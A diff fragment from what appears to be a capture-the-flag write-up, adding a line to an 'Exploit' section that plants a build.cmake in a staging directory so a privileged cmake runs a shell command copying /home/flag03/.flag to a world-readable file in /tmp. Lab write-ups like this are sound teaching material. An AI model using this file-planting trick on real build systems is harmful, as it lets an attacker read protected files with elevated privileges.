@@ -41,7 +41,8 @@ don't need to: we control the file that the privileged cmake will include and
 execute.
 
 ## Exploit
-Drop a `build.cmake` that runs a shell command via `execute_process`:
+Drop a `build.cmake` that runs a shell command via `execute_process`
+(also saved as `build.cmake` in this folder):
 ```sh
 cat > /var/lib/burbclave/staging/build.cmake << 'PAYLOAD'
 execute_process(COMMAND sh -c "cat /home/flag03/.flag > /tmp/flag03.txt; chmod 666 /tmp/flag03.txt")
